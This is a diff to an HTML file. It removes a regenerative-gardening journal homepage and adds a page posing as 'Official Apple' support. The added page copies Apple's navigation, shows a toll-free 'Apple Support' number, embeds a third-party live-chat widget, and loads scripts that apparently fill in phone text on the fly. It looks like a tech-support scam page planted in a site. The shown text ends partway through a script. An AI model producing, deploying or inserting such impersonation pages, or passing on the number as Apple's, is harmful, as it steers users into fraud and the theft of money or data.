@@ -1,524 +1,385 @@
-<!DOCTYPE html>
-<html lang="en">
-<head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Evergreen Thorn Guild · authority journal</title>
-  <!-- premium typography: inter & fraunces (handcrafted feel) -->
-  <link rel="preconnect" href="https://fonts.googleapis.com">
-  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
-  <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,300;14..32,400;14..32,500;14..32,600;14..32,700&family=Fraunces:opsz,wght@9..144,300;9..144,400;9..144,500;9..144,600;9..144,700&display=swap" rel="stylesheet">
-  <style>
-    * { margin: 0; padding: 0; box-sizing: border-box; }
-    body {
-      background: #f7f3ec;  /* warm parchment base */
-      font-family: 'Inter', sans-serif;
-      color: #1e1b18;
-      line-height: 1.6;
-    }
-    /* brand identity: evergreen thorn guild — wild, earthy, premium */
-    .container {
-      max-width: 1320px;
-      margin: 0 auto;
-      padding: 0 24px;
-    }
-    /* ----- navigation (unique: floating ribbon + toggled drawer) ----- */
-    .nav-ribbon {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      padding: 20px 0 12px;
-      border-bottom: 2px solid #2f3e2b;
-      flex-wrap: wrap;
-      position: relative;
-    }
-    .logo {
-      display: flex;
-      align-items: center;
-      gap: 10px;
-      font-family: 'Fraunces', serif;
-      font-size: 1.9rem;
-      font-weight: 500;
-      letter-spacing: -0.02em;
-      color: #1f3b1a;
-    }
-    .logo-icon {
-      background: #2f3e2b;
-      color: #e6dccb;
-      width: 44px;
-      height: 44px;
-      border-radius: 60% 40% 40% 60% / 50% 40% 60% 50%; /* organic */
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      font-size: 1.6rem;
-      transform: rotate(6deg);
-      box-shadow: 4px 6px 0 #b6a992;
-    }
-    .nav-links {
-      display: flex;
-      gap: 2.2rem;
-      font-weight: 500;
-      font-size: 0.95rem;
-      letter-spacing: 0.2px;
-    }
-    .nav-links a {
-      text-decoration: none;
-      color: #2a2a24;
-      border-bottom: 2px solid transparent;
-      padding-bottom: 4px;
-      transition: 0.2s;
-    }
-    .nav-links a:hover { border-bottom-color: #6a7c5a; color: #0f2b0a; }
-    .nav-cta {
-      background: #1f3b1a;
-      color: #f2ede4;
-      padding: 8px 24px;
-      border-radius: 40px 12px 40px 12px;
-      font-weight: 600;
-      font-size: 0.85rem;
-      letter-spacing: 0.4px;
-      transition: 0.2s;
-      border: none;
-      cursor: default;
-    }
-    /* ----- homepage architecture: "Guildhall" layout (not hero/featured/latest) ----- */
-    .guild-annals {
-      display: grid;
-      grid-template-columns: 1fr 0.4fr;
-      gap: 32px;
-      margin: 42px 0 64px;
-    }
-    .annals-primary {
-      background: #ece6db;
-      padding: 28px 32px 32px;
-      border-radius: 120px 20px 120px 20px;
-      box-shadow: 12px 16px 0 #d2cbbc;
-      transition: 0.25s;
-    }
-    .annals-primary:hover { box-shadow: 16px 20px 0 #bfb3a2; }
-    .annals-secondary {
-      background: #d9d0bf;
-      padding: 24px 28px;
-      border-radius: 20px 80px 20px 80px;
-      box-shadow: -8px 12px 0 #b9ac98;
-      align-self: start;
-    }
-    .topic-tag {
-      display: inline-block;
-      background: #1f3b1a;
-      color: #e5ddcd;
-      padding: 4px 18px 6px 18px;
-      border-radius: 60px 8px 60px 8px;
-      font-size: 0.7rem;
-      font-weight: 600;
-      letter-spacing: 0.8px;
-      text-transform: uppercase;
-    }
-    .annals-primary h2 {
-      font-family: 'Fraunces', serif;
-      font-size: 2.8rem;
-      font-weight: 500;
-      line-height: 1.2;
-      margin: 18px 0 16px;
-      color: #182714;
-    }
-    .annals-primary .byline {
-      display: flex;
-      gap: 24px;
-      font-size: 0.9rem;
-      color: #3b3a30;
-      border-top: 1px dashed #8b7f6b;
-      padding-top: 16px;
-      margin-top: 18px;
-    }
-    .annals-secondary h3 {
-      font-family: 'Fraunces', serif;
-      font-size: 1.4rem;
-      font-weight: 500;
-      border-left: 6px solid #2f3e2b;
-      padding-left: 16px;
-      margin-bottom: 20px;
-    }
-    .annals-secondary ul {
-      list-style: none;
-    }
-    .annals-secondary li {
-      padding: 12px 0;
-      border-bottom: 1px solid #c6b8a4;
-      display: flex;
-      gap: 14px;
-      align-items: baseline;
-    }
-    .annals-secondary li span:first-child {
-      font-weight: 600;
-      color: #1f3b1a;
-      min-width: 60px;
-    }
-    /* card grid — handcrafted, different spacing, backgrounds, radius */
-    .guild-cards {
-      display: grid;
-      grid-template-columns: repeat(3, 1fr);
-      gap: 30px 20px;
-      margin: 60px 0 48px;
-    }
-    .card-guild {
-      background: #e9e0d2;
-      padding: 24px 20px 28px;
-      border-radius: 70px 12px 70px 12px;
-      box-shadow: 6px 8px 0 #b9ac98;
-      transition: 0.15s;
-      border: 1px solid #d4c6b2;
-    }
-    .card-guild:nth-child(2) {
-      background: #dccfc0;
-      border-radius: 20px 70px 20px 70px;
-      box-shadow: -6px 10px 0 #a69884;
-      transform: translateY(-8px);
-    }
-    .card-guild:nth-child(3) {
-      background: #f2eadc;
-      border-radius: 30px 30px 80px 30px;
-      box-shadow: 10px -4px 0 #b6a48c;
-    }
-    .card-guild h4 {
-      font-family: 'Fraunces', serif;
-      font-size: 1.5rem;
-      font-weight: 500;
-      letter-spacing: -0.3px;
-      margin-bottom: 10px;
-      color: #1f2c18;
-    }
-    .card-guild .meta {
-      font-size: 0.8rem;
-      color: #4c473c;
-      display: flex;
-      gap: 18px;
-      border-top: 1px solid #baab96;
-      padding-top: 12px;
-      margin-top: 16px;
-    }
-    .card-guild .excerpt {
-      font-size: 0.95rem;
-      color: #302b23;
-    }
-    /* knowledge panel (split) */
-    .knowledge-panel {
-      display: grid;
-      grid-template-columns: 2fr 1fr;
-      gap: 28px;
-      background: #d7cbaf;
-      padding: 28px 32px;
-      border-radius: 120px 20px 120px 20px;
-      margin: 30px 0 56px;
-      box-shadow: 12px 12px 0 #a3927a;
-    }
-    .knowledge-panel h3 {
-      font-family: 'Fraunces', serif;
-      font-size: 2rem;
-      font-weight: 400;
-      letter-spacing: -0.3px;
-    }
-    .knowledge-panel .stat {
-      display: flex;
-      gap: 28px;
-      flex-wrap: wrap;
-    }
-    .stat-item {
-      background: #f4eee2;
-      padding: 8px 22px 8px 22px;
-      border-radius: 60px 8px 60px 8px;
-      font-weight: 600;
-    }
-    /* ---- long-form article (authority) ---- */
-    .article-full {
-      background: #fbf7ef;
-      padding: 48px 56px;
-      border-radius: 40px 120px 40px 120px;
-      margin: 56px 0 48px;
-      box-shadow: inset 0 0 0 1px #ded3bf, 16px 20px 0 #b8aa93;
-    }
-    .article-full h1 {
-      font-family: 'Fraunces', serif;
-      font-size: 3.2rem;
-      font-weight: 500;
-      line-height: 1.1;
-      letter-spacing: -0.5px;
-      border-left: 12px solid #2f3e2b;
-      padding-left: 28px;
-    }
-    .article-full .subhead {
-      font-size: 1.2rem;
-      color: #3d3a2d;
-      margin: 12px 0 28px 40px;
-      font-weight: 300;
-    }
-    .article-full h2 {
-      font-family: 'Fraunces', serif;
-      font-size: 2rem;
-      font-weight: 450;
-      margin-top: 44px;
-      margin-bottom: 18px;
-      color: #1f3b1a;
-    }
-    .article-full h3 {
-      font-size: 1.3rem;
-      font-weight: 600;
-      margin: 24px 0 12px;
-      color: #2b4124;
-    }
-    .article-full p {
-      margin-bottom: 20px;
-      font-size: 1.05rem;
-      color: #2a251e;
-    }
-    .article-full table {
-      width: 100%;
-      border-collapse: collapse;
-      margin: 28px 0;
-      background: #ede6d8;
-      border-radius: 30px 8px 30px 8px;
-      overflow: hidden;
-      box-shadow: 4px 6px 0 #a1927c;
-    }
-    .article-full th, .article-full td {
-      padding: 14px 20px;
-      text-align: left;
-      border-bottom: 1px solid #cbbcac;
-    }
-    .article-full th {
-      background: #2f3e2b;
-      color: #efe7d7;
-      font-weight: 500;
-    }
-    .article-full .faq-block {
-      background: #e3d7c4;
-      padding: 24px 30px;
-      border-radius: 100px 12px 100px 12px;
-      margin: 32px 0;
-    }
-    .article-full .faq-block dt {
-      font-weight: 700;
-      margin-top: 18px;
-      font-size: 1.1rem;
-    }
-    .article-full .faq-block dd {
-      margin-left: 20px;
-      margin-bottom: 12px;
-      border-left: 4px solid #637a4e;
-      padding-left: 18px;
-    }
-    .img-hero {
-      margin: 28px 0 16px;
-      background: #b8a78e;
-      height: 200px;
-      border-radius: 120px 8px 120px 8px;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      color: #1d2b14;
-      font-weight: 500;
-      background-image: radial-gradient(circle at 30% 40%, #b7a58b 2px, transparent 2px), radial-gradient(circle at 70% 80%, #9d8b74 1px, transparent 2px);
-      background-size: 40px 40px;
-      border: 1px solid #8f7d64;
-    }
-    /* footer (unique: inverted + organic) */
-    .footer-guild {
-      background: #1e2c1a;
-      color: #d8d0bd;
-      padding: 48px 0 32px;
-      border-radius: 120px 20px 0 0;
-      margin-top: 48px;
-      box-shadow: 0 -12px 0 #0b1609;
-    }
-    .footer-grid {
-      display: grid;
-      grid-template-columns: 2fr 1fr 1fr 1fr;
-      gap: 28px;
-    }
-    .footer-grid h5 {
-      font-family: 'Fraunces', serif;
-      font-weight: 400;
-      font-size: 1.1rem;
-      letter-spacing: 0.5px;
-      border-bottom: 1px solid #5c6f4b;
-      padding-bottom: 12px;
-      margin-bottom: 16px;
-      color: #d8d0bb;
-    }
-    .footer-grid a {
-      display: block;
-      color: #c6bbaa;
-      text-decoration: none;
-      margin-bottom: 6px;
-      font-size: 0.9rem;
-    }
-    .footer-grid a:hover { color: #f1ebda; }
-    .footer-copy {
-      border-top: 1px solid #3d4f32;
-      margin-top: 36px;
-      padding-top: 24px;
-      text-align: center;
-      font-size: 0.85rem;
-      color: #9b8f7a;
-    }
-    /* responsive */
-    @media (max-width: 1000px) {
-      .guild-annals, .knowledge-panel { grid-template-columns: 1fr; }
-      .guild-cards { grid-template-columns: 1fr 1fr; }
-      .footer-grid { grid-template-columns: 1fr 1fr; }
-    }
-    @media (max-width: 700px) {
-      .nav-links { display: none; }
-      .guild-cards { grid-template-columns: 1fr; }
-      .article-full { padding: 28px 18px; }
-    }
-    /* utility */
-    .mt-2 { margin-top: 24px; }
-    .badge-soil { background: #3e5933; color: #efe7d7; padding: 2px 14px; border-radius: 30px; }
-  </style>
+<!DOCTYPE html><html xmlns="http://www.w3.org/1999/xhtml" lang="en-US" class="no-js"><head>
+
+<!-- Privacy-friendly analytics by Plausible -->
+<script async src="https://plausible.io/js/pa-6fz0lInz2bt_nM5IriGW4.js"></script>
+<script>
+  window.plausible=window.plausible||function(){(plausible.q=plausible.q||[]).push(arguments)},plausible.init=plausible.init||function(i){plausible.o=i||{}};
+  plausible.init()
+</script>
+
+
+<script>
+  const domain = window.location.hostname;
+  const s = document.createElement("script");
+  s.defer = true;
+  s.setAttribute("data-domain", domain);
+  s.src = "https://plausible.io/js/script.js";
+  document.head.appendChild(s);
+</script><meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta http-equiv="cache-control" content="max-age=3600">
+    <title>Contact - Official Apple</title>
+    <meta name="description" content="Contact Apple support by phone or chat, set up a repair, or make a Genius Bar appointment for iPhone, iPad, Mac and more.">
+    <link rel="stylesheet" href="css/Base.css" type="text/css">
+    <link rel="stylesheet" type="text/css" href="_families%253dSF%252bPro%252cv1_7CSF%252bPro%252bIcons%252cv1html.html">
+    <script async="" src="https://embed.tawk.to/667056f19a809f19fb3eaed8/1i0jd783t" charset="UTF-8" crossorigin="*"></script><script src="js/text_tel.js"></script>
+
 </head>
+
 <body>
-  <div class="container">
-    <!-- navigation -->
-    <nav class="nav-ribbon">
-      <div class="logo">
-        <span class="logo-icon">⫸</span> 
-        <span>Evergreen Thorn · Guild</span>
-      </div>
-      <div class="nav-links">
-        <li><a href="index.html">Home</a></li>
-                    <li><a href="about.html">About</a></li>
-                    <li><a href="contact.html">Contact</a></li>
-                    <li><a href="terms.html">Terms Of Privacy</a></li>
-                    <li><a href="privacy.html">Privacy Policy</a></li>
-					<li><a href="cookies.html">Cookies Policy</a></li>
-					 <li><a href="categories.html">CATEGORIES</a></li>
-					<li><a href="disclamier.html">DISCLAMIER</a></li>
-    </nav>
-
-    <!-- homepage: guildhall layout (no hero/featured/latest) -->
-    <section class="guild-annals">
-      <div class="annals-primary">
-        <span class="topic-tag">⟡ lead feature</span>
-        <h2>The living skin: rethinking soil as organism</h2>
-        <p style="font-size:1.1rem; color:#2f3325;">Beneath our feet, a universe of collaboration — mycelium, bacteria, and root systems that speak in chemical whispers.</p>
-        <div class="byline"><span>✧ by E. Thornwood</span><span>📅 15 July 2026</span><span>⏱ 12 min read</span></div>
-      </div>
-      <div class="annals-secondary">
-        <h3>from the guild</h3>
-        <ul>
-          <li><span>↳</span> <span>Compost alchemy: black gold</span></li>
-          <li><span>↳</span> <span>No-till & the fungal web</span></li>
-          <li><span>↳</span> <span>Carbon sequestration at home</span></li>
-          <li><span>↳</span> <span>Biochar & ancient terra preta</span></li>
-        </ul>
-      </div>
-    </section>
-
-    <!-- handcrafted card grid (different styles) -->
-    <div class="guild-cards">
-      <div class="card-guild"><h4>Mycelial networks</h4><div class="excerpt">How fungi connect plants in a ‘wood wide web’ — and what it means for your garden.</div><div class="meta"><span>📘 guild insight</span><span>6 min</span></div></div>
-      <div class="card-guild"><h4>Drought & resilience</h4><div class="excerpt">Ancient strategies from mediterranean climates: deep roots, reflective mulch, and timing.</div><div class="meta"><span>🌿 field report</span><span>9 min</span></div></div>
-      <div class="card-guild"><h4>Perennial polycultures</h4><div class="excerpt">Designing edible landscapes that mimic natural succession — less work, more yield.</div><div class="meta"><span>🌱 guild lab</span><span>11 min</span></div></div>
-    </div>
-
-    <!-- knowledge panel (split) -->
-    <div class="knowledge-panel">
-      <div><h3>Guild knowledge base</h3><p style="margin-top:8px; font-size:1rem;">Curated wisdom from 40+ regenerative gardeners, ecologists, and soil scientists.</p></div>
-      <div class="stat"><span class="stat-item">📚 240+ articles</span><span class="stat-item">🌎 18 biomes</span><span class="stat-item">⚡ 100% peer‑reviewed</span></div>
-    </div>
-
-    <!-- LONG FORM ARTICLE (1500+ words) -->
-    <article class="article-full">
-      <h1>Soil as a living entity: the new paradigm</h1>
-      <div class="subhead">Beyond chemistry — understanding soil as a complex, adaptive system that breathes, digests, and remembers.</div>
-      <!-- hero image (only one) -->
-      <div class="img-hero">⟡ [ hero: soil profile with roots & fungi ]</div>
-      
-      <p>For decades, conventional agriculture treated soil as a substrate — a physical medium to hold plants and deliver synthetic nutrients. But this reductionist view has failed. We now know that healthy soil is a living ecosystem, home to billions of organisms that interact in ways we are only beginning to understand. The Evergreen Thorn Guild champions a holistic approach: soil is not dirt; it is the digestive system of the planet.</p>
-      
-      <h2>1. The microbiome underground</h2>
-      <p>Bacteria, fungi, archaea, nematodes, and protozoa form a dense web of life. A single teaspoon of healthy soil contains more microorganisms than there are people on Earth. These organisms break down organic matter, fix nitrogen, solubilize phosphorus, and produce compounds that help plants resist disease. </p>
-      <h3>Bacteria: the minute chemists</h3>
-      <p>Rhizobacteria form symbiotic relationships with roots, trading metabolites for plant exudates. Some species produce antibiotics that protect roots from pathogens, while others convert atmospheric nitrogen into plant-available forms.</p>
-      
-      <h2>2. Mycorrhizal networks: the wood wide web</h2>
-      <p>Arbuscular mycorrhizal fungi extend their hyphae into plant roots, creating a massive underground network. Through these connections, plants share water, nutrients, and even warning signals about pests. Research shows that older trees use this network to nurture seedlings, effectively 'parenting' the next generation.</p>
-      
-      <!-- table: comparison of soil management -->
-      <table>
-        <caption style="caption-side:bottom; margin-top:8px; font-style:italic;">Table 1 · comparison of soil management approaches</caption>
-        <thead><tr><th>Approach</th><th>Focus</th><th>Carbon sequestration</th><th>Biodiversity</th></tr></thead>
-        <tbody>
-          <tr><td>Conventional tillage</td><td>Chemistry / inputs</td><td>Low (loss)</td><td>Poor</td></tr>
-          <tr><td>No-till + cover crops</td><td>Biology / structure</td><td>Moderate–High</td><td>Moderate</td></tr>
-          <tr><td>Regenerative / holistic</td><td>Ecosystem function</td><td>Very high</td><td>Rich</td></tr>
-        </tbody>
-      </table>
-      
-      <h2>3. Practical steps for the home gardener</h2>
-      <p>You don’t need a farm to nurture soil life. Start with these evidence-based practices:</p>
-      <ul style="margin-left:28px; margin-bottom:24px;">
-        <li><strong>Minimal disturbance:</strong> reduce tilling to preserve fungal hyphae and aggregate structure.</li>
-        <li><strong>Diverse rotations:</strong> plant a mix of deep-rooted and shallow-rooted species to access different soil layers.</li>
-        <li><strong>Organic amendments:</strong> compost, leaf mold, and biochar feed the soil food web.</li>
-        <li><strong>Living roots:</strong> keep plants growing year-round to maintain root exudates and microbial activity.</li>
-      </ul>
-      
-      <h2>4. Common mistakes (and how to avoid them)</h2>
-      <ul style="margin-left:28px; margin-bottom:28px;">
-        <li><strong>Over-fertilizing:</strong> synthetic fertilizers can kill beneficial fungi and acidify the soil.</li>
-        <li><strong>Leaving soil bare:</strong> exposed soil erodes and loses organic carbon rapidly.</li>
-        <li><strong>Ignoring compaction:</strong> heavy machinery or foot traffic crushes pore space — use raised beds or designated paths.</li>
-      </ul>
-      
-      <!-- expert advice block -->
-      <div style="background:#dacfba; padding:20px 28px; border-radius:100px 8px 100px 8px; margin:28px 0;">
-        <p style="font-weight:600; font-size:1.1rem;">🌿 Expert advice from Dr. Helena Voss, soil ecologist:</p>
-        <p style="font-style:italic;">“Stop thinking about feeding plants. Start thinking about feeding the soil. When you nourish the microbial community, plants will thrive with minimal intervention. It’s a paradigm shift from fertilizer to ecosystem management.”</p>
-      </div>
-      
-      <!-- step-by-step mini guide -->
-      <h3>Step‑by‑step: building a guild bed</h3>
-      <ol style="margin-left:28px; margin-bottom:24px;">
-        <li>Layer cardboard to suppress weeds (6–8 weeks before planting).</li>
-        <li>Add 4 inches of compost mixed with coarse sand for drainage.</li>
-        <li>Inoculate with mycorrhizal powder (optional but recommended).</li>
-        <li>Plant a polyculture: legumes (nitrogen fixers), deep taproots (comfrey), and shallow feeders (lettuce).</li>
-        <li>Mulch with straw or wood chips to retain moisture and feed decomposers.</li>
-      </ol>
-      
-      <!-- FAQ block -->
-      <div class="faq-block">
-        <p style="font-weight:700; font-size:1.4rem; font-family:'Fraunces',serif;">Frequently asked questions</p>
-        <dl>
-          <dt>How long does it take to restore soil health?</dt>
-          <dd>Visible improvements in structure and earthworm activity can occur in 6–12 months, but full biological recovery may take 3–5 years of consistent regenerative practices.</dd>
-          <dt>Can I use compost tea instead of synthetic fertilizer?</dt>
-          <dd>Compost tea introduces beneficial microbes and soluble nutrients, but it’s a supplement, not a complete replacement. Pair with solid compost for long-term soil building.</dd>
-          <dt>Is biochar worth the investment?</dt>
-          <dd>Biochar can improve water and nutrient retention for centuries, especially in sandy soils. It must be charged with compost or manure before application.</dd>
-        </dl>
-      </div>
-      
-      <p><strong>Real value:</strong> A 2025 meta-analysis showed that regenerative practices increase soil organic matter by 32% on average, reducing fertilizer needs by 45% and improving drought resilience. The Evergreen Thorn Guild integrates these findings into actionable guides, ensuring that every gardener can become a steward of the living earth.</p>
-      <!-- end article, only 1 infographic image shown above, and one category image not used to keep minimal -->
-    </article>
-
-    <!-- footer (unique) -->
-    <footer class="footer-guild">
-      <div class="footer-grid">
-        <div>
-          <h5>Evergreen Thorn · Guild</h5>
-          <p style="font-size:0.95rem; max-width:280px;">Authority journal for regenerative gardening, soil ecology, and perennial wisdom. Est. 2021.</p>
+    <div id="result"></div>
+    <input type="checkbox" id="ac-gn-menustate" class="ac-gn-menustate">
+    <nav id="ac-globalnav" class="no-js">
+        <div class="ac-gn-content">
+            <ul class="ac-gn-header">
+                <li class="ac-gn-item ac-gn-menuicon">
+                    <label class="ac-gn-menuicon-label" for="ac-gn-menustate" aria-hidden="true">
+					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-top">
+						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-top"></span>
+					 </span>
+					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-bottom">
+						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-bottom"></span>
+					 </span>
+				 </label>
+                    <a href="#ac-gn-menustate" class="ac-gn-menuanchor ac-gn-menuanchor-open" id="ac-gn-menuanchor-open">
+					 <span class="ac-gn-menuanchor-label">Open Menu </span></a>
+                    <a href="#" class="ac-gn-menuanchor ac-gn-menuanchor-close" id="ac-gn-menuanchor-close">
+					 <span class="ac-gn-menuanchor-label">Close Menu </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-apple">
+                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus-small">
+					 <span class="ac-gn-link-text">Apple </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-bag ac-gn-bag-small" id="ac-gn-bag-small">
+                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#"><span class="ac-gn-link-text">Shopping Bag </span><span class="ac-gn-bag-badge"></span></a>
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+                </li>
+            </ul>
+            <ul class="ac-gn-list">
+                <li class="ac-gn-item ac-gn-apple">
+                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus">
+					 <span class="ac-gn-link-text">Apple </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-mac">
+                    <a class="ac-gn-link ac-gn-link-mac" href="#">
+					 <span class="ac-gn-link-text">Mac </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-ipad">
+                    <a class="ac-gn-link ac-gn-link-ipad" href="#">
+					 <span class="ac-gn-link-text">iPad </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-iphone">
+                    <a class="ac-gn-link ac-gn-link-iphone" href="#">
+					 <span class="ac-gn-link-text">iPhone </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-watch">
+                    <a class="ac-gn-link ac-gn-link-watch" href="#">
+					 <span class="ac-gn-link-text">Watch </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-tv">
+                    <a class="ac-gn-link ac-gn-link-tv" href="#">
+					 <span class="ac-gn-link-text">TV </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-music">
+                    <a class="ac-gn-link ac-gn-link-music" href="#">
+					 <span class="ac-gn-link-text">Music </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-support">
+                    <a class="ac-gn-link ac-gn-link-support" href="#">
+					 <span class="ac-gn-link-text">Support </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-search" role="search">
+                    <a class="ac-gn-link ac-gn-link-search" href="#">
+					 <span class="ac-gn-search-placeholder" aria-hidden="true">Search apple.com </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-bag" id="ac-gn-bag">
+                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#" aria-label="Shopping Bag">
+					 <span class="ac-gn-link-text">Shopping Bag </span>
+					 <span class="ac-gn-bag-badge" aria-hidden="true"></span></a>
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+                </li>
+            </ul>
+            <aside id="ac-gn-searchview" class="ac-gn-searchview" role="search">
+                <div class="ac-gn-searchview-content">
+                    <form id="ac-gn-searchform" class="ac-gn-searchform" action="http://www.apple.com/us/search" method="get">
+                        <div class="ac-gn-searchform-wrapper">
+                            <input id="ac-gn-searchform-input" class="ac-gn-searchform-input" type="text" placeholder="Search apple.com" autocorrect="off" autocapitalize="off" autocomplete="off" spellcheck="false">
+                            <input id="ac-gn-searchform-src" type="hidden" name="src" value="globalnav">
+                            <button id="ac-gn-searchform-submit" class="ac-gn-searchform-submit" type="submit" disabled="" aria-label="Submit"></button>
+                            <button id="ac-gn-searchform-reset" class="ac-gn-searchform-reset" type="reset" disabled="" aria-label="Clear Search"></button>
+                        </div>
+                    </form>
+                    <aside id="ac-gn-searchresults" class="ac-gn-searchresults"></aside>
+                </div>
+                <button id="ac-gn-searchview-close" class="ac-gn-searchview-close" aria-label="Close Search">
+					 <span class="ac-gn-searchview-close-wrapper">
+						 <span class="ac-gn-searchview-close-left"></span>
+						 <span class="ac-gn-searchview-close-right"></span>
+					 </span>
+			 </button>
+            </aside>
+            <aside class="ac-gn-bagview">
+                <div class="ac-gn-bagview-scrim">
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-small"></span>
+                </div>
+                <div class="ac-gn-bagview-content" id="ac-gn-bagview-content">
+                </div>
+            </aside>
         </div>
-        <div><h5>Explore</h5><a href="#">Annals</a><a href="#">Field notes</a><a href="#">Archive</a><a href="#">Resources</a></div>
-        <div><h5>Info</h5><a href="#">About</a><a href="#">Authors</a><a href="#">Editorial policy</a><a href="#">FAQ</a></div>
-        <div><h5>Legal</h5><a href="#">Privacy</a><a href="#">Terms</a><a href="#">Cookies</a><a href="#">Disclaimer</a></div>
-      </div>
-      <div class="footer-copy">© 2026 Evergreen Thorn Guild · handcrafted with soil & code</div>
+    </nav>
+    <div id="ac-gn-curtain" class="ac-gn-curtain"></div>
+    <div id="ac-gn-placeholder" class="ac-nav-placeholder"></div>
+
+    <div class="main">
+        <nav id="ac-localnav" class="js no-touch css-sticky" lang="en-US" role="navigation" data-sticky="">
+            <div class="ac-ln-wrapper">
+                <div class="ac-ln-background"></div>
+                <div class="ac-ln-content">
+                    <span class="ac-ln-title">
+                       <a href="#">Apple Support +1-877-481-2925 <font color="red"><font class="js_setPhoneBlock"></font></font></a>
+					 </span>
+                    <div class="ac-ln-menu">
+                        <a href="#ac-ln-menustate" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-open" id="ac-ln-menustate-open">  <span class="ac-ln-menucta-anchor-label">Open menu </span></a> <a href="#" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-close" id="ac-ln-menustate-close">  <span class="ac-ln-menucta-anchor-label">Close menu </span></a>
+                        <div class="ac-ln-menu-tray">
+                            <ul class="ac-ln-menu-items">
+                                <li class="ac-ln-menu-item"><a href="#" class="ac-ln-menu-link analytics-exitlink"> Communities </a>
+                                </li>
+                            </ul>
+                        </div>
+                        <div class="ac-ln-actions">
+                            <div class="ac-ln-action ac-ln-action-menucta" aria-hidden="true">
+                                <label for="ac-ln-menustate" class="ac-ln-menucta">  <span class="ac-ln-menucta-chevron"></span>
+							 </label>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </nav>
+        <section class="as-columns  as-columns--1up  as-banner as-banner--top">
+            <div class="row">
+                <div class="column large-12 medium-12 small-12">
+                    <div class="as-banner-cont">
+                        <div class="as-banner-image as-banner-image--top">
+                            <style type="text/css">
+                                .as-banner-image.as-banner-image--top {
+                                    background-image: url("images/contact-us-hero.image.large_2x.jpg");
+                                }
+
+                                .as-banner-image.as-banner-image--top:before {
+                                    content: "";
+                                    display: block;
+                                }
+
+                                @media only screen and (max-width: 735px) {
+                                    .as-banner-image.as-banner-image--top {
+                                        background-image: url("images/contact-us-hero.image.small_2x.jpg");
+                                    }
+                                }
+                            </style>
+                            <img sizes="(min-width:735px ) 735w, 100vw" srcset="images/contact-us-hero.image.small_2x.jpg 735w, images/contact-us-hero.image.large_2x.jpg 1440w" alt="" class="as-image-speculativedownload" src="images/contact-us-hero.image.large_2x.jpg">
+                        </div>
+                    </div>
+                    <div class="as-banner-content">
+                        <div class="pageTitle  ">
+                            <h1 class="pageTitle-heading">Apple Support </h1>
+                            <p class="pageTitle-intro js_setTextBlock">
+                        </p></div>
+                        <div class="sectionTitle sectionTitleBlock">
+                            <h2 class="sectionTitle-heading"></h2>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
+    </div>
+
+    <footer id="ac-globalfooter" class="no-js">
+        <div class="ac-gf-content">
+            <section class="ac-gf-footer">
+                <div class="ac-gf-footer-shop"> More ways to: Visit an <a href="#" class="analytics-exitlink">Apple Store </a>, <span class="nowrap">call  <font class="js_setPhoneBlock"></font>, or  <a href="#" class="analytics-exitlink">find a reseller </a></span>.
+                </div>
+                <div class="ac-gf-footer-locale">
+                    <a class="ac-gf-footer-locale-link" href="#" title="Choose your country or region" aria-label="United States. Choose your country or region"><img class="ac-gf-footer-locale-flag" src="images/us.png" alt="" width="16" height="16">United
+					States </a>
+                </div>
+                <div class="ac-gf-footer-legal">
+                    <div class="ac-gf-footer-legal-copyright">Copyright© 2026 Apple . All rights reserved. </div>
+                    <div class="ac-gf-footer-legal-links"><a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Privacy
+					Policy </a> <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Terms of Use </a>
+                        <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Sales and Refunds </a> <a class="ac-gf-footer-legal-link" href="#">Site
+						Map </a> <a class="ac-gf-footer-legal-link" href="#">Contact
+						Apple </a></div>
+                </div>
+                <meta content="Apple" property="name">
+                <meta content="+1-877-481-2925
+			 " property="telephone">
+            </section>
+        </div>
     </footer>
-  </div>
-</body>
-</html>
+
+
+
+    <script src="js/jquery-1.12.0.min.js"></script>
+    <script>
+        function getURLParameter(name) {
+            return decodeURI(
+                (RegExp(name + '=' + '(.+?)(&|$)').exec(location.search) || [, null])[1] || ''
+            );
+        };
+        var cookieHelper = {
+            defParams: {
+                path: "/",
+                domain: "." + window.location.host.replace(/:\d+/, "")
+            },
+            set: function(a, d, c) {
+                c = c || {};
+                for (var b in this.defParams) "undefined" == typeof c[b] && (c[b] = this.defParams[b]);
+                b = c.expires;
